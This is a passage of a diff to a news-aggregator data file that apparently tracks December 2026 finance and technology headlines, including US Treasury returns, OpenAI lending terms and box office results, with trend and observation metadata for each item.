-     "summary": "今年，美国国债的回报率再次低于现金，这也使其创下了四十多年来最糟糕的多年期跑输表现。 根据美银汇编的数据，期限超过12个月的美国国债在2026年的回报率几近于持平，而三个月期短期国库券(常被视为现金替代品)的回报率则超过了3%。这使得美国国债有望在六年里第五次跑输现金——这是自1981年有数据记录以来的首次。 这一黯淡走势表明，尽管封锁措施早已结束，但疫情及其引发的通胀飙升仍在持续动荡华尔街。那次通胀飙升以及随后的多次通胀上涨，促使美联储多次加息，给债券持有人造成了资本损失。",
-     "source": "东方财富资讯",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "95797c7931dd",
-     "keywords_zh": [
-      "美联储"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:95797c7931dd",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富资讯"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富资讯",
-       "title": "美债六年来第五次跑输现金！逾四十年来最长债市寒冬何时结束？",
-       "url": "https://bond.eastmoney.com/news/1326,202612213959991852.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       20
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "“要么收入增长，要么出售算力”！OpenAI贷款方要求收紧融资条件",
-     "url": "https://wallstreetcn.com/articles/3788540",
-     "time": "12-21 08:48",
-     "ts": 1797814138,
-     "summary": "随着市场对OpenAI偿债能力的担忧日益加剧，贷款机构正在提高融资门槛，该公司为算力投资进行融资变得更加困难。 12月20日，据英国《金融时报》报道，知情人士透露，OpenAI在寻求以芯片作为抵押获得融资时，面临贷款机构提出的更高要求，包括缩短贷款融资合同期限——在近期谈判中，贷款机构要求将合同期限从通常的5年缩短至最短3年。 报道指出，多位知情人士称，贷款方的疑虑集中在OpenAI能否履行承诺，芯片融资的条款按最终客户的信用状况设定；私募资本机构还要求OpenAI在租约到期",
-     "source": "华尔街见闻",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "80f7e361a56c",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:80f7e361a56c",
-     "cluster_size": 1,
-     "sources": [
-      "华尔街见闻"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "华尔街见闻",
-       "title": "“要么收入增长，要么出售算力”！OpenAI贷款方要求收紧融资条件",
-       "url": "https://wallstreetcn.com/articles/3788540"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       21
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Anthropic 研究封锁引发科技界集体反对！英伟达、马斯克与 Sacks 加入声讨",
-     "url": "https://wallstreetcn.com/articles/3788548",
-     "time": "12-21 08:45",
-     "ts": 1797813937,
-     "summary": "Anthropic 宣布限制旗下 Claude 模型协助外部 AI 研究的计划，在一个周末内演变为科技行业的集体声讨。这场风波已从社区论坛蔓延至英伟达、科技投资人与前白宫政策官员层面，直接威胁该公司的商业客户关系与行业公信力。 英伟达官方账号周六深夜发布帖子，援引 CEO 黄仁勋此前的开源言论，含蓄却清晰地表达对 Anthropic 政策的异议——该帖子截至周日下午浏览量已超过 290 万次。英伟达既是 Anthropic 的投资方，Anthropic 上周刚刚成为英伟达新芯",
-     "source": "华尔街见闻",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "053ef518a32f",
-     "keywords_zh": [
-      "英伟达",
-      "人工智能",
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "topic:fc6faef30699",
-     "cluster_size": 1,
-     "sources": [
-      "华尔街见闻"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "华尔街见闻",
-       "title": "Anthropic 研究封锁引发科技界集体反对！英伟达、马斯克与 Sacks 加入声讨",
-       "url": "https://wallstreetcn.com/articles/3788548"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       22
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
       ],
       "agenda_layers": [
        "market"
@@ -24649,11 +25145,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       23
+       23,
+       27
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -24666,69 +25163,6 @@ window.DATA = {
        "market"
       ],
       "time_windows": 1
-     }
-    },
-    {
-     "title": "华尔街见闻早餐FM-Radio | 2026年12月21日",
-     "url": "https://wallstreetcn.com/articles/3788493",
-     "time": "12-21 07:00",
-     "ts": 1797807623,
-     "summary": "华见早安之声 要闻精选 中国 部署明年“三农”工作，中共中央总书记作出重要指示，要求抓好粮食等重要农产品稳产保供，强调持续筑牢基础，扎实推进乡村全面振兴。 中央财办韩文秀：慎重出台有收缩效应的增量政策，明年将实施更加积极有效的财政政策，加强对AI就业影响的监测和应对。 国常会：深化公立医院改革，健全预算管理制度，部署防灾减灾救灾和安全生产工作。 人形机器人国家标准体系建设指南发布，到2028年至少完成100项关键标准。 外交部回应美国贸易部长称将出台新措施追踪芯片去向：中方在",
-     "source": "华尔街见闻",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "3928ee5db1ff",
-     "keywords_zh": [
-      "人工智能",
-      "机器人",
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "topic:36c7b155046b",
-     "cluster_size": 1,
-     "sources": [
-      "华尔街见闻"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "华尔街见闻",
-       "title": "华尔街见闻早餐FM-Radio | 2026年12月21日",
-       "url": "https://wallstreetcn.com/articles/3788493"
-      }
-     ],
-     "trajectory": {
-      "label": "rebound",
-      "points": [
-       9,
-       32,
-       29,
-       11,
-       9,
-       24,
-       11,
-       24
-      ],
-      "observations": 24,
-      "first_seen": 1791216446
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 3,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 23
      }
     },
     {
@@ -24766,389 +25200,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       25
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "RF Industries Q4 2026 Earnings Preview",
-     "url": "https://seekingalpha.com/news/4684359-rf-industries-q4-2026-earnings-preview",
-     "time": "12-21 06:35",
-     "ts": 1797806100,
-     "summary": "",
-     "source": "Seeking Alpha",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "7a02dd525f6c",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:7a02dd525f6c",
-     "cluster_size": 1,
-     "sources": [
-      "Seeking Alpha"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Seeking Alpha",
-       "title": "RF Industries Q4 2026 Earnings Preview",
-       "url": "https://seekingalpha.com/news/4684359-rf-industries-q4-2026-earnings-preview"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       26
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Trump claims 3-point interest rate cut could generate $20T over a decade",
-     "url": "https://seekingalpha.com/news/4684880-trump-claims-3-point-interest-rate-cut-could-generate-20t-over-a-decade",
-     "time": "12-21 06:15",
-     "ts": 1797804951,
-     "summary": "",
-     "source": "Seeking Alpha",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "b313db39f105",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:b313db39f105",
-     "cluster_size": 1,
-     "sources": [
-      "Seeking Alpha"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Seeking Alpha",
-       "title": "Trump claims 3-point interest rate cut could generate $20T over a decade",
-       "url": "https://seekingalpha.com/news/4684880-trump-claims-3-point-interest-rate-cut-could-generate-20t-over-a-decade"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       27
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "SA Asks: Who would be most impacted by Nvidia's new revenue-sharing model?",
-     "url": "https://seekingalpha.com/news/4684878-sa-asks-who-would-be-most-impacted-by-nvidias-new-revenue-sharing-model",
-     "time": "12-21 06:05",
-     "ts": 1797804301,
-     "summary": "",
-     "source": "Seeking Alpha",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "807b92517848",
-     "keywords_zh": [
-      "英伟达"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:807b92517848",
-     "cluster_size": 1,
-     "sources": [
-      "Seeking Alpha"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Seeking Alpha",
-       "title": "SA Asks: Who would be most impacted by Nvidia's new revenue-sharing model?",
-       "url": "https://seekingalpha.com/news/4684878-sa-asks-who-would-be-most-impacted-by-nvidias-new-revenue-sharing-model"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
+       25,
        28
       ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Musk plans to remove engagement metrics from X’s main feed in design overhaul",
-     "url": "https://seekingalpha.com/news/4684879-musk-plans-to-remove-engagement-metrics-from-x-s-main-feed-in-design-overhaul",
-     "time": "12-21 05:54",
-     "ts": 1797803691,
-     "summary": "",
-     "source": "Seeking Alpha",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "dab3b08c77e2",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:dab3b08c77e2",
-     "cluster_size": 1,
-     "sources": [
-      "Seeking Alpha"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Seeking Alpha",
-       "title": "Musk plans to remove engagement metrics from X’s main feed in design overhaul",
-       "url": "https://seekingalpha.com/news/4684879-musk-plans-to-remove-engagement-metrics-from-x-s-main-feed-in-design-overhaul"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       29
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "SpaceX scrubs Starship Flight 16 after ground system propellant leak",
-     "url": "https://seekingalpha.com/news/4684877-spacex-scrubs-starship-flight-16-after-ground-system-propellant-leak",
-     "time": "12-21 04:55",
-     "ts": 1797800140,
-     "summary": "",
-     "source": "Seeking Alpha",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "be0debf0b7a6",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:be0debf0b7a6",
-     "cluster_size": 1,
-     "sources": [
-      "Seeking Alpha"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Seeking Alpha",
-       "title": "SpaceX scrubs Starship Flight 16 after ground system propellant leak",
-       "url": "https://seekingalpha.com/news/4684877-spacex-scrubs-starship-flight-16-after-ground-system-propellant-leak"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       30
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "AI boom masks rising stock market volatility, with peak expected in late 2027: SocGen",
-     "url": "https://seekingalpha.com/news/4684876-ai-boom-masks-rising-stock-market-volatility-with-peak-expected-in-late-2027-socgen",
-     "time": "12-21 04:47",
-     "ts": 1797799635,
-     "summary": "",
-     "source": "Seeking Alpha",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "f6fd70b4d042",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:f6fd70b4d042",
-     "cluster_size": 1,
-     "sources": [
-      "Seeking Alpha"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Seeking Alpha",
-       "title": "AI boom masks rising stock market volatility, with peak expected in late 2027: SocGen",
-       "url": "https://seekingalpha.com/news/4684876-ai-boom-masks-rising-stock-market-volatility-with-peak-expected-in-late-2027-socgen"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       31
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Is ‘Doomsday’ a big enough hit to save Disney’s ageing Avengers?",
-     "url": "https://www.ft.com/content/a9297b37-50b7-476b-9e6e-a853bba8138c",
-     "time": "12-21 04:30",
-     "ts": 1797798637,
-     "summary": "Questions remain over whether the Hollywood studio can continue to rely on revenue from the superhero franchise",
-     "source": "Financial Times",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "d8098a239fd2",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:d8098a239fd2",
-     "cluster_size": 1,
-     "sources": [
-      "Financial Times"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Financial Times",
-       "title": "Is ‘Doomsday’ a big enough hit to save Disney’s ageing Avengers?",
-       "url": "https://www.ft.com/content/a9297b37-50b7-476b-9e6e-a853bba8138c"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       32
-      ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -25200,12 +25257,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "rebound",
+      "label": "surge",
       "points": [
        5,
-       33
+       33,
+       29
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -25255,181 +25313,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
-      "points": [
-       34
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "'Dunesday' shattered domestic box office records but didn't live up to analysts' lofty expectations",
-     "url": "https://www.cnbc.com/2026/12/20/dunesday-shatters-box-office-records-best-weekend-ever.html",
-     "time": "12-21 02:18",
-     "ts": 1797790709,
-     "summary": "Disney and Marvel's \"Avengers: Doomsday\" and Warner Bros.' \"Dune: Part Three\" boosted the weekend box office to an estimated record of $460.2 million.",
-     "source": "CNBC",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "658268de5727",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:658268de5727",
-     "cluster_size": 1,
-     "sources": [
-      "CNBC"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "CNBC",
-       "title": "'Dunesday' shattered domestic box office records but didn't live up to analysts' lofty expectations",
-       "url": "https://www.cnbc.com/2026/12/20/dunesday-shatters-box-office-records-best-weekend-ever.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       35
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "China’s AI industry is in a dark mood",
-     "url": "https://www.ft.com/content/24659e1c-618d-406c-94f8-df24e8de44bd",
-     "time": "12-21 02:00",
-     "ts": 1797789601,
-     "summary": "Setbacks severely dented the ability to keep pace with increasingly powerful American models",
-     "source": "Financial Times",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "f035804d63f6",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:f035804d63f6",
-     "cluster_size": 1,
-     "sources": [
-      "Financial Times"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Financial Times",
-       "title": "China’s AI industry is in a dark mood",
-       "url": "https://www.ft.com/content/24659e1c-618d-406c-94f8-df24e8de44bd"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       36
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "‘This keeps me awake at night’: Could rogue AI agents empty my bank account and life savings?",
-     "url": "https://www.marketwatch.com/story/this-keeps-me-awake-at-night-could-rogue-ai-agents-empty-my-bank-account-and-life-savings-814bf053",
-     "time": "12-21 01:05",
-     "ts": 1797786300,
-     "summary": "The National Security Agency warned that AI’s ability to improve itself could overwhelm current security defenses.",
-     "source": "MarketWatch",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "43e61587af2d",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:43e61587af2d",
-     "cluster_size": 1,
-     "sources": [
-      "MarketWatch"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "MarketWatch",
-       "title": "‘This keeps me awake at night’: Could rogue AI agents empty my bank account and life savings?",
-       "url": "https://www.marketwatch.com/story/this-keeps-me-awake-at-night-could-rogue-ai-agents-empty-my-bank-account-and-life-savings-814bf053"
-      }
-     ],
-     "trajectory": {
       "label": "surge",
       "points": [
-       38,
-       36,
-       37,
-       19,
-       24,
-       37,
-       43,
-       37
+       34,
+       30
       ],
-      "observations": 10,
-      "first_seen": 1797602329
+      "observations": 2,
+      "first_seen": 1797820161
      },
      "resonance": {
       "confirmed": false,
@@ -25440,65 +25330,7 @@ window.DATA = {
       "agenda_layers": [
        "market"
       ],
-      "time_windows": 8
-     }
-    },
-    {
-     "title": "My brother is broke. My parents are selling him their $850,000 house at a discount. Am I selfish to object?",
-     "url": "https://www.marketwatch.com/story/my-brother-is-broke-my-parents-are-selling-him-their-850-000-house-at-a-discount-am-i-selfish-to-object-463404b8",
-     "time": "12-21 00:45",
-     "ts": 1797785100,
-     "summary": "“My father has diabetes, my mother has arthritis, and neither has long-term-care insurance.”",
-     "source": "MarketWatch",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "446aaacc68e4",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:446aaacc68e4",
-     "cluster_size": 1,
-     "sources": [
-      "MarketWatch"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "MarketWatch",
-       "title": "My brother is broke. My parents are selling him their $850,000 house at a discount. Am I selfish to object?",
-       "url": "https://www.marketwatch.com/story/my-brother-is-broke-my-parents-are-selling-him-their-850-000-house-at-a-discount-am-i-selfish-to-object-463404b8"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       18,
-       23,
-       36,
-       11,
-       38
-      ],
-      "observations": 5,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 4
+      "time_windows": 1
      }
     },
     {
@@ -25537,11 +25369,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "surge",
       "points": [
-       39
+       39,
+       31
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -25591,11 +25424,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "surge",
       "points": [
-       40
+       40,
+       32
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -25647,16 +25481,16 @@ window.DATA = {
      "trajectory": {
       "label": "surge",
       "points": [
-       35,
        34,
        35,
        20,
        25,
        38,
        44,
-       41
+       41,
+       33
       ],
-      "observations": 15,
+      "observations": 16,
       "first_seen": 1797477985
      },
      "resonance": {
@@ -25669,231 +25503,6 @@ window.DATA = {
        "market"
       ],
       "time_windows": 11
-     }
-    },
-    {
-     "title": "Stocks just surged out of correction territory — why that’s actually bad news for the bulls",
-     "url": "https://www.marketwatch.com/story/stocks-just-surged-out-of-correction-territory-why-thats-actually-bad-news-for-the-bulls-fb09e4c4",
-     "time": "12-20 21:00",
-     "ts": 1797771600,
-     "summary": "Contrarian analysts continue to believe the market’s trend is down",
-     "source": "MarketWatch",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "3ec4a41040d9",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:3ec4a41040d9",
-     "cluster_size": 1,
-     "sources": [
-      "MarketWatch"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "MarketWatch",
-       "title": "Stocks just surged out of correction territory — why that’s actually bad news for the bulls",
-       "url": "https://www.marketwatch.com/story/stocks-just-surged-out-of-correction-territory-why-thats-actually-bad-news-for-the-bulls-fb09e4c4"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       10,
-       42
-      ],
-      "observations": 2,
-      "first_seen": 1797773346
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 2
-     }
-    },
-    {
-     "title": "上单电机、接 CarPlay，蔚来这回“违背祖训”了",
-     "url": "https://wallstreetcn.com/articles/3788543",
-     "time": "12-20 20:45",
-     "ts": 1797770715,
-     "summary": "作者 | 周智宇 12月20日，蔚来创始人、董事长、CEO李斌在媒体沟通会上反复提到一个数字——18%。 这个数字说的是2026年10月整个30万元级以上轿车市场纯电车型的渗透率。李斌认为，这对蔚来而言是个极大的市场。“全新ET5T就是我们希望改变这一现状的一个宣言。”李斌说。 要从奔驰、宝马、奥迪手里争取到这批买家，蔚来先改了自己坚持多年的两条规矩。 12月19日晚，蔚来发布全新ET5T，主品牌首次推出单电机后驱车型。新车计划明年4月上旬开始交付，蔚来这次省去了公布预售价的",
-     "source": "华尔街见闻",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "c8a5f32ee5cd",
-     "keywords_zh": [
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:c8a5f32ee5cd",
-     "cluster_size": 1,
-     "sources": [
-      "华尔街见闻"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "华尔街见闻",
-       "title": "上单电机、接 CarPlay，蔚来这回“违背祖训”了",
-       "url": "https://wallstreetcn.com/articles/3788543"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       13,
-       43
-      ],
-      "observations": 2,
-      "first_seen": 1797773346
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 2
-     }
-    },
-    {
-     "title": "黄金牛市建立在“货币价值怀疑论”之上，只有“AI大幅提升生产力”和“美国整顿财政”才会击溃黄金",
-     "url": "https://wallstreetcn.com/articles/3788542",
-     "time": "12-20 20:43",
-     "ts": 1797770583,
-     "summary": "据追风交易台消息，德意志银行金属研究主管Daniel Ghali在12月18日发布的研报中认为，当前黄金牛市的底层逻辑是货币价值正系统性遭受侵蚀，驱动力来自四个相互强化的结构性力量。 第一，疫情后美国国债熊市持续，机构投资者对黄金的配置需求因此上升。 第二，地缘政治分裂加剧，推动各国央行持续买入黄金作为储备资产。 第三，财富效应过度积累，零售投资者和家族办公室——尤其是亚洲地区——将黄金作为财富储藏手段。 第四，全球流动性扩张推高了金融资产的分母端估值。 报告认为，美联储即便",
-     "source": "华尔街见闻",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "6596f189f989",
-     "keywords_zh": [
-      "人工智能",
-      "黄金",
-      "美联储",
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [
-      "黄金ETF华安"
-     ],
-     "relevance_score": 6,
-     "topic_id": "topic:2d60ceec6e3a",
-     "cluster_size": 1,
-     "sources": [
-      "华尔街见闻"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "华尔街见闻",
-       "title": "黄金牛市建立在“货币价值怀疑论”之上，只有“AI大幅提升生产力”和“美国整顿财政”才会击溃黄金",
-       "url": "https://wallstreetcn.com/articles/3788542"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       14,
-       44
-      ],
-      "observations": 2,
-      "first_seen": 1797773346
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 2
-     }
-    },
-    {
-     "title": "The economics of Manchester United’s decline",
-     "url": "https://www.ft.com/content/b63daae0-adcd-47b0-85c7-ae3bd61925f7",
-     "time": "12-20 20:00",
-     "ts": 1797768001,
-     "summary": "The fall of a footballing giant reveals the costs of a broken production function",
-     "source": "Financial Times",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "40a4cacc3132",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:40a4cacc3132",
-     "cluster_size": 1,
-     "sources": [
-      "Financial Times"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Financial Times",
-       "title": "The economics of Manchester United’s decline",
-       "url": "https://www.ft.com/content/b63daae0-adcd-47b0-85c7-ae3bd61925f7"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       24,
-       45
-      ],
-      "observations": 2,
-      "first_seen": 1797773346
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 2
      }
     },
     {
@@ -25931,67 +25540,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "surge",
       "points": [
        28,
-       46
+       46,
+       34
       ],
-      "observations": 2,
-      "first_seen": 1797773346
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 2
-     }
-    },
-    {
